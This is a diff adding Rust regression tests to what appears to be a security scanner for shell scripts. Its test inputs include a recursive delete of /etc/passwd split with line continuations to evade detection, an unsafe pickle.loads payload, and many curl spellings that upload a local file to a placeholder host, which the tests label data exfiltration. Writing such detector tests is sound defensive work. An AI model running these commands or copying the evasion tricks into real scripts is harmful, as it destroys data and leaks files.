@@ -50,6 +50,48 @@ fn full_bash_scan_keeps_persistence_evidence_near_the_rpc_frame_limit() {
 }
 
 #[test]
+fn full_bash_scan_keeps_trailing_inline_python_near_the_rpc_frame_limit() {
+    // Regression for #14554: the inline extractor's budget must scale with the
+    // input like the rule engine's does, otherwise padding anywhere below the
+    // frame limit silently drops the interpreter payload at the tail.
+    let noise = concat!(
+        "# setup step\nset -euo pipefail\n",
+        "mkdir -p \"$HOME/work\" || true\n",
+        "echo \"preparing\" >> \"$HOME/log.txt\"\n",
+        "for f in *.txt; do\n",
+        "    [ -f \"$f\" ] && cp \"$f\" \"$HOME/work/\" || echo \"skip $f\"\n",
+        "done\n",
+    );
+    let encoded_block = serde_json::to_string(noise).unwrap().len() - 2;
+    let near_frame_limit = (4 * 1024 * 1024 - 2048) / encoded_block;
+    for repeats in [7_000, near_frame_limit] {
+        let mut code = String::from("rm -rf /tmp/x\n");
+        code.push_str(&noise.repeat(repeats));
+        code.push_str("python3 -c 'import pickle; pickle.loads(data)'\n");
+        let result = scan(&code, Language::Bash, None, "regex");
+        eprintln!(
+            "full Bash scan with inline payload: {} code bytes, {} ms",
+            code.len(),
+            result.elapsed_ms
+        );
+        assert!(result.ok, "{} bytes: {}", code.len(), result.summary);
+        assert_eq!(result.language, Language::Python, "{} bytes", code.len());
+        let rule_ids: Vec<&str> = result
+            .findings
+            .iter()
+            .map(|finding| finding.rule_id.as_str())
+            .collect();
+        for expected in ["py-unsafe-deserialization", "shell-recursive-delete"] {
+            assert!(
+                rule_ids.contains(&expected),
+                "{} bytes: missing {expected} in {rule_ids:?}",
+                code.len()
+            );
+        }
+    }
+}
+
+#[test]
 fn full_bash_scan_preserves_findings_across_prefilter_threshold() {
     for len in [249_999, 250_000] {
         let mut code = String::from("crontab -l\n");
@@ -899,5 +941,77 @@ fn indented_persistence_boundaries_remain_exact() {
             .find(|item| item.rule_id == "shell-persistence")
             .unwrap_or_else(|| panic!("{code:?}: missing shell-persistence"));
         assert_eq!(finding.evidence, [expected_evidence], "{code:?}");
+    }
+}
+
+/// Regression for continuation-split ANSI-C openers (`$\<LF>'...'` /
+/// `$\<CRLF>'...'`): an escaped quote inside the ANSI-C string must not
+/// desynchronize quote tracking and hide a following split command.
+#[test]
+fn scan_detects_recursive_delete_after_split_ansi_c_opener() {
+    for sample in [
+        "echo $\\\n'a\\'b'; r\\\nm -rf /etc/passwd",
+        "echo $\\\r\n'a\\'b'; r\\\r\nm -rf /etc/passwd",
+    ] {
+        let result = scan(sample, Language::Bash, None, "regex");
+        assert!(result.ok, "{sample:?}: {}", result.summary);
+        assert!(
+            result
+                .findings
+                .iter()
+                .any(|finding| finding.rule_id == "shell-recursive-delete"),
+            "expected shell-recursive-delete for: {sample:?}"
+        );
+    }
+}
+
+/// `curl` uploads must be reported whichever spelling carries the file: a short
+/// option cluster ending in `d`, `F` or `T`, or one of the sibling `--data-*`
+/// and `--json` options that read a file with `@`.
+#[test]
+fn curl_file_uploads_are_reported_in_every_option_spelling() {
+    for code in [
+        "curl -d @data.txt http://x",
+        "curl -T data.txt http://x",
+        "curl -F file=@data.txt http://x",
+        "curl -sd @data.txt http://x",
+        "curl -sSd @data.txt http://x",
+        "curl -sd@data.txt http://x",
+        "curl -sT data.txt http://x",
+        "curl -sF file=@data.txt http://x",
+        "curl -Ffile=@data.txt http://x",
+        "curl --json @data.txt http://x",
+        "curl --data-ascii @data.txt http://x",
+        "curl --data-urlencode @data.txt http://x",
+        "curl --data-urlencode name@data.txt http://x",
+    ] {
+        let result = scan(code, Language::Bash, None, "regex");
+        assert!(result.ok, "{code:?}: {}", result.summary);
+        assert!(
+            result
+                .findings
+                .iter()
+                .any(|f| f.rule_id == "shell-data-exfil"),
+            "{code:?} must be reported by shell-data-exfil: {:?}",
+            result.findings
+        );
+    }
+
+    for code in [
+        "curl -s http://x",
+        "curl -sd name=value http://x",
+        "curl -sL -o out.bin http://x",
+        "curl --data-urlencode name=value http://x",
+    ] {
+        let result = scan(code, Language::Bash, None, "regex");
+        assert!(result.ok, "{code:?}: {}", result.summary);
+        assert!(
+            result
+                .findings
+                .iter()
+                .all(|f| f.rule_id != "shell-data-exfil"),
+            "{code:?} uploads no file and must stay quiet: {:?}",
+            result.findings
+        );
     }
 }
